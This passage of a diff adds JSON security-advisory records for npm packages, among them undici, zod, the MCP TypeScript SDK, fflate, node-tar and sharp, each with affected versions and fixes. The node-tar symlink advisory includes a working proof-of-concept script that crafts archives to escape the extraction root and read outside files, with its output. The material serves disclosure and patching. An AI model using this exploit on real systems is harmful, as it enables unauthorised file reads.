+      "description": "### Impact\n\nundici's `fetch()` verifies Subresource Integrity (SRI) metadata by looking up the algorithm token in a lowercase-only set, but the SRI specification defines a valid token by its ASCII-lowercase form. A correct but non-lowercase token such as `SHA256-...` or `Sha256-...` is therefore treated as unknown and skipped. When no recognized algorithm remains, undici treats the integrity list as empty and accepts the response, so a server that returns a body different from the pinned digest passes the check.\n\nAn application that pins a response with a valid uppercase or mixed-case SRI token receives attacker-controlled bytes with no integrity error. The attacker needs only to control the response body, not the application's integrity metadata. The issue affects response integrity only. The regression was introduced in undici 7.15.0; releases 7.14.0 and earlier lowercase the token and are not affected.\n\n### Patches\n\nUpgrade to `7.30.1` or `8.12.2`. undici now normalizes the algorithm token to ASCII lowercase before validating it and before selecting the strongest algorithm, so case variants of SHA-256, SHA-384, and SHA-512 are verified correctly.\n\n### Workarounds\n\nUse lowercase algorithm tokens (`sha256`, `sha384`, `sha512`) in `integrity` metadata.",
+      "severity": "medium",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:H/A:N",
+        "score": 5.9
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-23T22:12:57Z",
+      "updated_at": "2026-10-23T22:13:18Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "undici"
+          },
+          "vulnerable_version_range": ">= 7.15.0, < 7.30.1",
+          "first_patched_version": "7.30.1"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "undici"
+          },
+          "vulnerable_version_range": ">= 8.0.0, < 8.12.2",
+          "first_patched_version": "8.12.2"
+        }
+      ],
+      "references": [
+        "https://github.com/nodejs/undici/security/advisories/GHSA-f72v-6w45-q472",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-109841",
+        "https://github.com/nodejs/undici/commit/18bc8a1e09d15bc45815154a289dcf6fd5254d00",
+        "https://github.com/nodejs/undici/commit/4f7ef6806e532ab9e29ccd6229b1b9d241e1b1f0",
+        "https://cna.openjsf.org/security-advisories.html",
+        "https://github.com/nodejs/undici/releases/tag/v7.30.1",
+        "https://github.com/nodejs/undici/releases/tag/v8.12.2",
+        "https://github.com/advisories/GHSA-f72v-6w45-q472"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-f72v-6w45-q472"
+    },
+    "GHSA-mrhx-c7xc-m3w5": {
+      "ghsa_id": "GHSA-mrhx-c7xc-m3w5",
+      "cve_id": "CVE-2023-54404",
+      "summary": "Zod can exhaust memory while validating oversized constrained collections",
+      "description": "Zod schema-validation library through 4.6.5 contains an uncontrolled resource consumption vulnerability that allows attackers to exhaust memory by submitting a large array to an application using an array schema without a length constraint. Attackers can exploit the handleArrayResult parse logic in $ZodArray, which accumulates every validation issue for each failing element with no cap or early termination, causing the process to allocate excessive issue objects and crash due to out-of-memory conditions.",
+      "severity": "high",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 7.5
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-01T18:32:46Z",
+      "updated_at": "2026-10-23T18:26:52Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "zod"
+          },
+          "vulnerable_version_range": "< 4.6.6",
+          "first_patched_version": "4.6.6"
+        }
+      ],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2023-54404",
+        "https://github.com/colinhacks/zod/issues/1872",
+        "https://github.com/colinhacks/zod/pull/6475",
+        "https://www.vulncheck.com/advisories/zod-uncontrolled-resource-consumption-via-array-validation",
+        "https://github.com/colinhacks/zod/pull/6652",
+        "https://github.com/colinhacks/zod/commit/a0ebf970f2d752e5f58527cd2942ff48be4f46bd",
+        "https://github.com/advisories/GHSA-mrhx-c7xc-m3w5"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-mrhx-c7xc-m3w5"
+    },
+    "GHSA-6prh-2h8m-c8cw": {
+      "ghsa_id": "GHSA-6prh-2h8m-c8cw",
+      "cve_id": "CVE-2026-111769",
+      "summary": "MCP TypeScript client SDK: HTTP client transports and OAuth requests followed cross-origin redirects and re-sent custom headers and request bodies",
+      "description": "### Summary\nIn affected versions, the SDK's HTTP client transports and OAuth requests followed redirects to any origin.\n\nIf an MCP server or authorization server redirected a request to another origin, that origin received custom request headers (such as an `X-API-Key` set in `requestInit.headers`) and the `mcp-session-id` header. On a `307` or `308` it also received the request body, including OAuth token requests with their `refresh_token` and `client_secret`.\n\nOn current runtimes `fetch` already drops the `Authorization` header across origins.\n\n### Am I affected?\nYes, if your application uses `StreamableHTTPClientTransport`, `SSEClientTransport`, or the SDK's OAuth client functions such as `auth()`. stdio clients are not affected.\n\nAffected versions:\n\n- `@modelcontextprotocol/sdk` all versions through 1.31.0\n- `@modelcontextprotocol/client` 2.0.0 through 2.2.0\n\n### Fix\nUpgrade to:\n\n- 1.x: `@modelcontextprotocol/sdk` 1.32.0 or later\n- 2.x: `@modelcontextprotocol/client` 2.3.0 or later\n\nRedirects are now followed only within the same origin, and not at all in browsers. If your MCP server or authorization server redirects to another origin on purpose, configure the final URL instead. Setting `redirectPolicy: 'follow'` on a transport restores the old behaviour and the exposure.\n\nIf a redirect may have reached a host you do not control, rotate the API keys and `client_secret` your application held and revoke its tokens.\n\nIf you cannot upgrade yet, pass a `fetch` that refuses redirects, for example `(url, init) => fetch(url, { ...init, redirect: 'error' })`.",
+      "severity": "medium",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:L/A:N",
+        "score": 6.5
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-20T18:26:30Z",
+      "updated_at": "2026-11-03T22:10:25Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/sdk"
+          },
+          "vulnerable_version_range": "< 1.32.0",
+          "first_patched_version": "1.32.0"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/client"
+          },
+          "vulnerable_version_range": ">= 2.0.0, < 2.3.0",
+          "first_patched_version": "2.3.0"
+        }
+      ],
+      "references": [
+        "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-6prh-2h8m-c8cw",
+        "https://github.com/modelcontextprotocol/typescript-sdk/pull/2901",
+        "https://github.com/modelcontextprotocol/typescript-sdk/pull/2902",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/30bfe5139f4b0825c90cd725f9a7e3f9af5e120d",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/433eb413dc305ebeb93b8ebcde0095a8fc0d5fa0",
+        "https://github.com/advisories/GHSA-6prh-2h8m-c8cw"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-6prh-2h8m-c8cw"
+    },
+    "GHSA-px8p-9vwx-vf98": {
+      "ghsa_id": "GHSA-px8p-9vwx-vf98",
+      "cve_id": "CVE-2026-45820",
+      "summary": "fflate unzipSync can enter an infinite loop when parsing malformed ZIP64 archives",
+      "description": "fflate through 0.8.2 is vulnerable to denial of service via an infinite loop in unzipSync(). A crafted ZIP archive with a central directory entry declaring compressed_size=0xFFFFFFFF (ZIP64 sentinel) but missing the required ZIP64 extra field tag 0x0001 causes z64e() to loop indefinitely due to out-of-bounds reads returning undefined, which coerces to 0, keeping the loop condition permanently true.",
+      "severity": "medium",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 7.5
+      },
+      "cwe_ids": [],
+      "published_at": "2026-07-22T09:32:13Z",
+      "updated_at": "2026-09-03T14:58:15Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "fflate"
+          },
+          "vulnerable_version_range": ">= 0.4.5, < 0.4.9",
+          "first_patched_version": "0.4.9"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "fflate"
+          },
+          "vulnerable_version_range": ">= 0.5.0, < 0.5.4",
+          "first_patched_version": "0.5.4"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "fflate"
+          },
+          "vulnerable_version_range": ">= 0.6.0, < 0.6.11",
+          "first_patched_version": "0.6.11"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "fflate"
+          },
+          "vulnerable_version_range": ">= 0.7.0, < 0.7.5",
+          "first_patched_version": "0.7.5"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "fflate"
+          },
+          "vulnerable_version_range": ">= 0.8.0, < 0.8.3",
+          "first_patched_version": "0.8.3"
+        }
+      ],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-45820",
+        "https://github.com/101arrowz/fflate/blob/f7873560ad229c22c4b23b06c6a3806ffde77569/src/index.ts#L2714",
+        "https://github.com/101arrowz/fflate/commit/e6d5e6e1076892f72770ac732d83c81da9f3316e",
+        "https://github.com/101arrowz/fflate/releases/tag/v0.8.3",
+        "https://github.com/advisories/GHSA-px8p-9vwx-vf98"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-px8p-9vwx-vf98"
+    },
+    "GHSA-46jr-4wx8-v453": {
+      "ghsa_id": "GHSA-46jr-4wx8-v453",
+      "cve_id": "CVE-2026-111768",
+      "summary": "MCP TypeScript SDK: One HTTP request within the default size limit could exhaust server memory during validation",
+      "description": "### Summary\nIn affected versions, servers put no limit on how many array elements and object keys they validated in one request. One HTTP request within the default 4 MiB size limit could exhaust the server's memory, and the process aborted with `JavaScript heap out of memory`.\n\nNo credentials are needed, unless you authenticate requests before they reach the SDK.\n\n### Am I affected?\nYes, if clients you do not fully trust can reach your server over HTTP. The risk is highest for `McpServer` tools whose input contains an array or a record. stdio-only servers are not affected.\n\nAffected versions:\n\n- `@modelcontextprotocol/sdk` 1.3.0 through 1.31.0\n- `@modelcontextprotocol/server` 2.0.0 through 2.2.0\n\n### Fix\nUpgrade to:\n\n- 1.x: `@modelcontextprotocol/sdk` 1.32.0 or later\n- 2.x: `@modelcontextprotocol/server` 2.3.0 or later\n\n**Upgrading alone changes nothing.** The patched versions add an `McpServer` option, `maxToolInputElements`, that is off by default. Make both of these changes:\n\n1. Set `maxToolInputElements` just above the largest input your tools need, for example `new McpServer(info, { maxToolInputElements: 10_000 })`. It counts array elements and object keys in a call's arguments. A call over the limit gets an `isError: true` result.\n2. Lower the request size limit to what your tools need. The option covers tool arguments only, and the size limit covers everything else. Set `maxRequestBodySize` on the transport or `createMcpHandler()`. If you parse the body yourself, for example with `express.json()` or Fastify, set that parser's limit.\n\nIf you cannot upgrade yet, make the second change. `maxRequestBodySize` needs `@modelcontextprotocol/sdk` 1.30.1 or `@modelcontextprotocol/server` 2.1.0. Below that, use a reverse proxy.",
+      "severity": "high",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 7.5
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-20T20:06:35Z",
+      "updated_at": "2026-10-20T20:06:38Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/sdk"
+          },
+          "vulnerable_version_range": ">= 1.3.0, < 1.32.0",
+          "first_patched_version": "1.32.0"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/server"
+          },
+          "vulnerable_version_range": ">= 2.0.0, < 2.3.0",
+          "first_patched_version": "2.3.0"
+        }
+      ],
+      "references": [
+        "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-46jr-4wx8-v453",
+        "https://github.com/modelcontextprotocol/typescript-sdk/pull/2926",
+        "https://github.com/modelcontextprotocol/typescript-sdk/pull/2927",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/6d8dbc6cb590edf766fcb66b636ca6b654e99c37",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/fd26801b3b387742fe24a90ed4b275dd6072209f",
+        "https://github.com/advisories/GHSA-46jr-4wx8-v453"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-46jr-4wx8-v453"
+    },
+    "GHSA-jm63-cq47-j5jp": {
+      "ghsa_id": "GHSA-jm63-cq47-j5jp",
+      "cve_id": "CVE-2026-111770",
+      "summary": "MCP  TypeScript server SDK: Shared transport or server instances delivered one HTTP client's messages to another",
+      "description": "### Summary\nIn affected versions, an MCP server reached over HTTP could deliver one client's responses and notifications to another client. This happened when clients shared one stateless transport, or one `McpServer` or `Server` instance.\n\nMessages were matched to a connection by JSON-RPC `id` alone. SDK clients number requests from 0, so ids collide in normal use.\n\n### Am I affected?\nYes, if more than one client can reach your HTTP endpoint and your code creates the transport or the server once at startup, instead of once per request or per session. Until this release, the README examples of `@modelcontextprotocol/hono`, `express`, `fastify` and `node` showed that pattern.\n\nAffected versions: `@modelcontextprotocol/server` 2.0.0 through 2.2.0.\n\nNot affected:\n\n- `createMcpHandler()` with a factory that builds a new server on every call\n- stdio servers\n- `@modelcontextprotocol/sdk` 1.26.0 and later\n\n### Fix\nUpgrade to `@modelcontextprotocol/server` 2.3.0 or later.\n\n**You also need to change your code.** The SDK now refuses to be shared, so an affected app fails requests after upgrading: a second `connect()` rejects with `ALREADY_CONNECTED`, and a stateless transport rejects its second request.\n\nChange to one of these:\n\n- **`createMcpHandler()`:** pass a factory that builds a new `McpServer` on every call.\n- **Per request:** build a new `McpServer` and a new transport inside the request handler.\n- **Per session:** set `sessionIdGenerator` and keep one `McpServer` and one transport per session.\n\nIf you cannot upgrade yet, the same change fixes affected versions.",
+      "severity": "high",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:L/A:H",
+        "score": 7.7
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-20T20:07:29Z",
+      "updated_at": "2026-10-20T20:08:02Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/server"
+          },
+          "vulnerable_version_range": ">= 2.0.0, < 2.3.0",
+          "first_patched_version": "2.3.0"
+        }
+      ],
+      "references": [
+        "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-jm63-cq47-j5jp",
+        "https://github.com/modelcontextprotocol/typescript-sdk/pull/2918",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/84804c22e45a662675a198f853b7f00063838a8d",
+        "https://github.com/advisories/GHSA-jm63-cq47-j5jp"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-jm63-cq47-j5jp"
+    },
+    "GHSA-rvq5-wwqv-78pq": {
+      "ghsa_id": "GHSA-rvq5-wwqv-78pq",
+      "cve_id": "CVE-2026-111771",
+      "summary": "MCP TypeScript SDK: Server bearer authentication accepted tokens issued for another service",
+      "description": "### Summary\nIn affected versions, the SDK's server-side bearer authentication had no way to check that a token was issued for your server (its audience). Where one authorization server issues tokens for several services, a valid token for another service was also accepted by your MCP server.\n\n### Am I affected?\nYes, if your HTTP server uses `requireBearerAuth()` or `verifyBearerToken()`, its authorization server also issues tokens for other services, and your `verifyAccessToken()` does not check the token's audience (`aud`) itself.\n\nAffected versions:\n\n- `@modelcontextprotocol/sdk` 1.6.0 through 1.31.0\n- `@modelcontextprotocol/server` 2.0.0 through 2.2.0\n- `@modelcontextprotocol/express` 2.0.0 through 2.0.1\n- `@modelcontextprotocol/server-legacy` 2.0.0 through 2.3.0\n\n### Fix\nUpgrade to:\n\n- 1.x: `@modelcontextprotocol/sdk` 1.32.0 or later\n- 2.x: `@modelcontextprotocol/server` 2.3.0 or later, together with `@modelcontextprotocol/express` 2.0.2 or later if you use it\n- `@modelcontextprotocol/server-legacy` 2.3.1 or later\n\n**Upgrading alone changes nothing.** The patched versions add an `expectedResource` setting that is off by default. To turn the check on, make both of these changes together:\n\n1. Pass the audience your authorization server puts in tokens for your server: `requireBearerAuth({ verifier, expectedResource: new URL('https://mcp.example.com/mcp') })`.\n2. Return the token's audience from `verifyAccessToken()` as `AuthInfo.resource`, also a `URL`.\n\nA token for another service then gets `401`. With only the first change, every request gets `401`.\n\nIf you cannot upgrade yet, reject any token whose `aud` does not include your server inside `verifyAccessToken()`. That closes the issue on every version.",
+      "severity": "medium",
+      "cvss": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:N",
+        "score": 6.8
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-20T19:43:36Z",
+      "updated_at": "2026-10-20T19:43:37Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/sdk"
+          },
+          "vulnerable_version_range": ">= 1.6.0, < 1.32.0",
+          "first_patched_version": "1.32.0"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/server"
+          },
+          "vulnerable_version_range": ">= 2.0.0, < 2.3.0",
+          "first_patched_version": "2.3.0"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/express"
+          },
+          "vulnerable_version_range": ">= 2.0.0, < 2.0.2",
+          "first_patched_version": "2.0.2"
+        },
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "@modelcontextprotocol/server-legacy"
+          },
+          "vulnerable_version_range": ">= 2.0.0, < 2.3.1",
+          "first_patched_version": "2.3.1"
+        }
+      ],
+      "references": [
+        "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-rvq5-wwqv-78pq",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/40f8f4e229d963cd7fd2890bda2aeebe7005299a",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/5a0724d14cf34a27a3b070224d2996cdd611df9f",
+        "https://github.com/modelcontextprotocol/typescript-sdk/commit/5a1867390b91b8836f49af76c45427279f513325",
+        "https://github.com/advisories/GHSA-rvq5-wwqv-78pq"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-rvq5-wwqv-78pq"
+    },
+    "GHSA-7c32-79xj-j3jp": {
+      "ghsa_id": "GHSA-7c32-79xj-j3jp",
+      "cve_id": "CVE-2026-140240",
+      "summary": "node-tar: A small archive exhausts memory or CPU through path-reservation bookkeeping",
+      "description": "### Summary\n\nThe GHSA-f5x3-32g6-xq36 fix bounded the depth (component count) of `entry.path` with `maxDepth`. The path-reservation code still computes every ancestor prefix of each reserved path, and its cost grows with the number of components multiplied by the path length. That bound doesn't apply to `linkpath`, nor to long components within the depth limit. Reservation state and some caches are also never released for the life of an extraction.\n\n\n### Details\n\n| # | Issue | Location | Default options |\n|---|---|---|---|\n| VULN-002 | `linkpath` has no depth or length bound and is reserved for every entry type. `getDirs` cost is quadratic in its length, so an archive of a few hundred bytes compressed aborts the Node process | `src/path-reservations.ts:25-38`, via `src/unpack.ts:729-734` | Yes (async `x`/`Unpack`) |\n| VULN-023 | Within `maxDepth`, very long components make the same `getDirs` computation exhaust memory (the depth fix bounds count, not length) | `src/path-reservations.ts:25-38`, via `src/unpack.ts:734` | Yes (async) |\n| VULN-009 | `PathReservations.#reservations` entries are never deleted, so ancestor strings for every entry are kept until the `Unpack` ends | `src/path-reservations.ts:64` | Yes (async) |\n| VULN-012 | The `normalizeUnicode` cache is capped by entry count (10k), not bytes, so long names make it large | `src/normalize-unicode.ts:5-35` | Yes (async) |\n| VULN-024 | `filesFilter` memoises every path prefix; memory grows with depth × length. The GHSA-r292 fix bounded recursion depth, not the memo | `src/list.ts:35-52` | Needs a file list |\n\nNot the same as open PR #470, which fixes a reservation deadlock when a linkpath is a parent of the entry path.\n\n\n### Proof of concept\n\n`exploit_tests/test_vuln_002_*`, `_023_`, `_009_`, `_012_` and `_024_`. Each test runs a control archive and an attack archive against the unmodified 7.5.22 build, with output recorded in `exploit_tests/evidence/`. All were run on macOS.\n\n\n### Impact\n\nAny service that extracts untrusted archives with the default async API can be made to exhaust memory or CPU, and crash, by a very small upload (VULN-002, VULN-023). The others raise memory use in long-running or large extractions.",
+      "severity": "high",
+      "cvss": {
+        "vector_string": null,
+        "score": null
+      },
+      "cwe_ids": [],
+      "published_at": "2026-12-02T01:23:10Z",
+      "updated_at": "2026-12-02T01:23:11Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "tar"
+          },
+          "vulnerable_version_range": "< 8.0.2",
+          "first_patched_version": "8.0.2"
+        }
+      ],
+      "references": [
+        "https://github.com/isaacs/node-tar/security/advisories/GHSA-7c32-79xj-j3jp",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-140240",
+        "https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2",
+        "https://github.com/isaacs/node-tar/commit/de87900752566867b422de0ebfe6592b30fa9786",
+        "https://github.com/isaacs/node-tar/releases/tag/v8.0.2",
+        "https://github.com/advisories/GHSA-7c32-79xj-j3jp"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-7c32-79xj-j3jp"
+    },
+    "GHSA-mhqm-9wj8-w7r4": {
+      "ghsa_id": "GHSA-mhqm-9wj8-w7r4",
+      "cve_id": "CVE-2026-140244",
+      "summary": "node-tar: Symlink containment bypass via nested symlink + '..' (lexical linkpath check)",
+      "description": "### Summary\n\nnode-tar checks that a symlink's target stays inside `cwd`, but the check is lexical. It runs `path.resolve(dirname, linkpath)`, which collapses `..` without following symlinks. Entry 1 `s1 -> .` is accepted because its target is cwd. Entry 2 `s2 -> s1/../secret.txt` resolves lexically to `<cwd>/secret.txt` and is accepted too. On disk the kernel resolves `s1` to cwd first and then applies `..`, so `s2` points to `<cwd>/../secret.txt`, outside the extraction root. Repeating `s1/` climbs further. node-tar rejects the direct form (`../secret.txt` gives TAR_ENTRY_ERROR), so it treats outside-pointing symlinks as in scope. This bypasses the linkpath containment added for GHSA-8qq5-rm4j-mr97 and related advisories.\n\n### Affected\n\ntar 7.5.22 (latest). `src/unpack.ts`, the `[STRIPABSOLUTEPATH]` normalize/startsWith('../') check and the `[SYMLINK]` path (`dist/esm/unpack.js` around lines 224-244 and 511-513).\n\n### Reproduction\n\ntar 7.5.22, tar-stream 3.2.2, node 22, Docker with `--network none`. `secret.txt` sits next to the extraction dir.\n\n```js\nconst tar = require('tar'), tarstream = require('tar-stream'), fs = require('fs'), path = require('path');\nconst base = process.argv[2]; const root = path.join(base,'root'); const ext = path.join(root,'ext');\nfs.mkdirSync(root,{recursive:true}); fs.writeFileSync(path.join(root,'secret.txt'),'CANARY\\n');\nconst ents = {\n direct: [{name:'evil',type:'symlink',linkname:'../secret.txt'}],\n dotdot_via_s1: [{name:'s1',type:'symlink',linkname:'.'},{name:'s2',type:'symlink',linkname:'s1/../secret.txt'}],\n hardlink_via_s1: [{name:'s1',type:'symlink',linkname:'.'},{name:'h',type:'link',linkname:'s1/../secret.txt'}],\n hardlink_abs: [{name:'h',type:'link',linkname:path.join(root,'secret.txt')}],\n file_through_link: [{name:'s1',type:'symlink',linkname:'.'},{name:'s2',type:'symlink',linkname:'s1/..'},{name:'s2/pwn.txt',type:'file',data:'X'}],\n};\n(async()=>{ for (const [k,es] of Object.entries(ents)) {\n  fs.rmSync(ext,{recursive:true,force:true}); fs.rmSync(path.join(root,'pwn.txt'),{force:true}); fs.mkdirSync(ext,{recursive:true});\n  const p = tarstream.pack(); for (const e of es) p.entry({name:e.name,type:e.type,linkname:e.linkname,mode:0o644}, e.data); p.finalize();\n  const chunks=[]; for await (const c of p) chunks.push(c); fs.writeFileSync(path.join(base,'t.tar'), Buffer.concat(chunks));\n  const warns=[]; try { await tar.x({file:path.join(base,'t.tar'), cwd:ext, onwarn:(c,m)=>warns.push(c)}); } catch(e){ warns.push('ERR '+e.message); }\n  const ls = fs.readdirSync(ext).map(n=>{try{return n+(fs.lstatSync(path.join(ext,n)).isSymbolicLink()?'->'+fs.readlinkSync(path.join(ext,n)):'')}catch(e){return n}});\n  let rd='-'; for (const n of ['evil','s2','h']) try { rd=n+':'+JSON.stringify(fs.readFileSync(path.join(ext,n),'utf8')); break;}catch(e){}\n  console.log(k.padEnd(18), 'warn=',JSON.stringify(warns),'entries=',JSON.stringify(ls),'read=',rd,'pwn_outside=',fs.existsSync(path.join(root,'pwn.txt')));\n}})();\n```\n\n```\ndirect             warn= [\"TAR_ENTRY_ERROR\"] entries= [] read= - pwn_outside= false\ndotdot_via_s1      warn= [] entries= [\"s1->.\",\"s2->s1/../secret.txt\"] read= s2:\"CANARY\\n\" pwn_outside= false\nhardlink_via_s1    warn= [\"TAR_ENTRY_ERROR\"] entries= [\"s1->.\"] read= - pwn_outside= false\nhardlink_abs       warn= [\"TAR_ENTRY_INFO\",\"TAR_ENTRY_ERROR\"] entries= [] read= - pwn_outside= false\nfile_through_link  warn= [\"TAR_ENTRY_ERROR\"] entries= [\"s1->.\",\"s2->s1/..\"] read= - pwn_outside= false\n```\n\nThe direct form is rejected (control). The two-step form extracts with no warning, and reading `s2` returns the file outside the root.\n\n### Impact and limits\n\nHardlinks through `s1/..` and writes through `s2/` are still blocked. The result is a planted symlink pointing outside the extraction root. Anything that later reads, serves, copies or archives the extracted tree follows it, which gives arbitrary file read (for example package installers, build or CI systems, and archive previewers). Estimated CVSS 3.1 AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:N/A:N (5.9).\n\n### Suggested fix\n\nValidate the symlink target on the real filesystem. Walk its components with lstat (as ENSURE_NO_SYMLINK does for entry paths) and reject a `..` that follows a symlink component, or resolve the existing prefix with realpath before the containment check.\n\nReported by Zachariah Mithani (zachariah@aplosai.com).",
+      "severity": "high",
+      "cvss": {
+        "vector_string": null,
+        "score": null
+      },
+      "cwe_ids": [],
+      "published_at": "2026-12-02T01:10:55Z",
+      "updated_at": "2026-12-02T01:10:57Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "tar"
+          },
+          "vulnerable_version_range": "< 8.0.0",
+          "first_patched_version": "8.0.0"
+        }
+      ],
+      "references": [
+        "https://github.com/isaacs/node-tar/security/advisories/GHSA-mhqm-9wj8-w7r4",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-140244",
+        "https://github.com/isaacs/node-tar/commit/23b368128b6cf7d4c26f2e302c0e4a82f70a6e3d",
+        "https://github.com/isaacs/node-tar/releases/tag/v8.0.0",
+        "https://github.com/advisories/GHSA-mhqm-9wj8-w7r4"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-mhqm-9wj8-w7r4"
+    },
+    "GHSA-wq5f-xc86-pv6w": {
+      "ghsa_id": "GHSA-wq5f-xc86-pv6w",
+      "cve_id": null,
+      "summary": "sharp : Vulnerability in librsvg dependency CVE-2026-96889",
+      "description": "### Impact\n\nA memory-related vulnerability has been discovered and fixed in the upstream librsvg dependency. When certain runtime-specific conditions apply, this vulnerability can lead to possible remote code execution (RCE) on glibc-based Linux.\n\n### Patches\n\n#### Using prebuilt binaries provided by sharp?\n\nMost people rely on the prebuilt binaries provided by sharp.\n\nPlease upgrade sharp to the latest version, currently 0.35.5, which provides librsvg 2.63.2.\n\n#### Using a globally-installed librsvg?\n\nPlease ensure you are using the latest librsvg 2.63.2.\n\n### Workarounds\n\nAdd the following to your code to prevent sharp from decoding SVG images.\n```js\nsharp.block({ operation: [\"VipsForeignLoadSvg\"] });\n```\n\nTo avoid RCE, ensure you are using a `node` executable binary compiled as a Position Independent Executable (PIE). Most Linux package managers already use this security-hardening feature however be warned that the \"official\" Node.js binaries do not.\n1",
+      "severity": "high",
+      "cvss": {
+        "vector_string": null,
+        "score": null
+      },
+      "cwe_ids": [],
+      "published_at": "2026-10-06T13:43:57Z",
+      "updated_at": "2026-10-06T13:43:58Z",
+      "withdrawn_at": null,
+      "vulnerabilities": [
+        {
+          "package": {
+            "ecosystem": "npm",
+            "name": "sharp"
+          },
+          "vulnerable_version_range": "< 0.35.5",
+          "first_patched_version": "0.35.5"
+        }
+      ],
+      "references": [
+        "https://github.com/lovell/sharp/security/advisories/GHSA-wq5f-xc86-pv6w",
+        "https://github.com/lovell/sharp/commit/96de105d9d36ab04c76c2b78b97255171630d236",
+        "https://github.com/lovell/sharp/releases/tag/v0.35.5",
+        "https://gitlab.gnome.org/GNOME/librsvg/-/work_items/1241",
+        "https://www.cve.org/CVERecord?id=CVE-2026-96889",
+        "https://github.com/advisories/GHSA-wq5f-xc86-pv6w"
+      ],
+      "html_url": "https://github.com/advisories/GHSA-wq5f-xc86-pv6w"
+    },
+    "GHSA-rgj7-g3m4-5g8c": {
+      "ghsa_id": "GHSA-rgj7-g3m4-5g8c",
+      "cve_id": null,
+      "summary": "sharp: Vulnerabilities in libheif: GHSA-g89c-p67h-r497 and GHSA-2jg2-4ch7-h545",
